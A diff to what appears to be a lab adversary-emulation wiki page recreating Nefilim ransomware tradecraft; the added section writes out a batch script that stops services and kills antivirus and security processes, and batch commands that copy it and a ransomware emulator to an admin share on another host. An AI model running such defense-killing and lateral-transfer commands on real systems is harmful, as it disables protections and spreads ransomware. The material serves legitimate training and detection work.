@@ -97,7 +97,7 @@ This dumps the user credentials:
 
 ![](https://github.com/btforensics/GPENBuddyT/blob/main/wiki_images/netpass.PNG)
 
-## 4.5 Discovery
+## 4.6 Discovery
 **T1082: System Information Discovery.** Nefilim queries the value of Cryptographic Machine GUID, which then used to produce a unique identifier for encryption/decryption processes. 
 
 Commands to use:
@@ -156,3 +156,51 @@ ipconfig
 hostname
 net localgroup administrators
 ```
+
+## 4.7. Initial Access
+
+**T1570: Lateral Tool Transfer.** Nefilim operators use batch files to transfer their tools and the Nefilim ransomware to their target machines. They utilize the “copy” command, WMI or PsExec to transfer the files to “C$\windows\temp”.  In this emulation, two batch files were created: copy_a.bat which contains a script that copies a.bat (a batch file that contains script to disable certain services), and copy_ran.bat which includes the script to copy nefilim_emulate.exe. The batch files were executed in the win10-client1 (192.168.1.11) machine transferring the files to ad-srv (192.168.1.2).   Listed below are the contents of each batch files.
+
+Create the contents of a.bat using the following. This is a script that will disable specific services in the target machine. 
+
+```
+net stop W3Svc /y
+taskkill /im fsgk32st.exe /f
+taskkill /im snsrv.exe /f
+taskkill /im qclean.exe /f
+taskkill /im netsession_win.exe /f
+taskkill /im smcgui.exe /f
+taskkill /im dwhwizrd.exe /f
+net stop / MMS /y
+sc config McTaskManager start= disabled
+taskkill /im wfxsnt40.exe /f
+net stop MSSQL$PRACTTICEBGC /y
+taskkill /im scanmailoutlook.exe /f
+taskkill /im masvc.exe /f
+sc config TSM start= disabled
+taskkill /im drwebdc.exe /f
+sc config NimbusWatcherService start= disabled
+taskkill /im ngctw32.exe /f
+taskkill /im thebat64.exe /f
+taskkill /im smsectrl.exe /f
+taskkill /im execstats.exe /f
+taskkill /im networkagent.exe /f
+```
+
+Create the content of copy_a.bat using the following. This will copy a.bat to the target machine. 
+
+```
+start copy a.bat \\ad-srv\c$\windows\temp\
+```
+
+Create the content of copy_ran.bat using the following. This will copy nefilim_emulate.exe which is the ransomware emulator to the target machine.
+
+```
+start copy nefilim_emulate.exe \\ad-srv\c$\Users\studentadmin\Documents\OperationBerenstain\
+```
+
+All of the files should be in the same folder, and would like like this. 
+
+![](https://github.com/btforensics/GPENBuddyT/blob/main/wiki_images/batchfiles.PNG)
+
+Run copy_a.bat and copy_ran.bat to copy the files over the target machine "ad-srv"
